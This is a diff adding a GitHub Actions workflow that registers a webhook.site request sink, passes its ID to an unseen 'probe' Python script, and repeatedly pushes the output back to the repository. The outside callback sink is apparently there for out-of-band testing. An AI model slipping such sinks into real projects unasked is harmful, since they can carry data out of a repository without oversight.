@@ -1,0 +1,43 @@
+name: i23984-probe3
+on:
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  probe3:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: '3.12'
+      - name: deps
+        run: pip install -q cryptography
+      - name: make sink
+        run: |
+          mkdir -p i23984_out
+          curl -sS -m 30 -X POST -H 'Content-Type: application/json' -d '{"default_status":200,"default_content":"ok","default_content_type":"text/plain"}' https://webhook.site/token > i23984_out/sink_probe3.json
+          echo "SINK_UUID=$(jq -r .uuid i23984_out/sink_probe3.json)" >> "$GITHUB_ENV"
+          git config user.name artex
+          git config user.email artex@local
+          git add i23984_out/sink_probe3.json
+          git commit -m "i23984 probe3 sink" || true
+          git pull --rebase origin main || true
+          git push || true
+      - name: probe
+        run: |
+          git config user.name artex
+          git config user.email artex@local
+          (while true; do sleep 30; git add i23984_out >/dev/null 2>&1 || true; git commit -m "i23984 probe3 partial" >/dev/null 2>&1 || true; git pull --rebase origin main >/dev/null 2>&1 || true; git push >/dev/null 2>&1 || true; done) &
+          echo $! > .p3_loop_pid
+          python3 i23984/i23984_probe3.py 2>&1 | tee i23984_out/probe3_log.txt
+          kill $(cat .p3_loop_pid) 2>/dev/null || true
+      - name: commit
+        if: always()
+        run: |
+          git config user.name artex
+          git config user.email artex@local
+          git add i23984_out || true
+          git commit -m "i23984 probe3 full" || true
+          for i in 1 2 3 4 5 6; do git pull --rebase origin main || true; git push && break; sleep 6; done
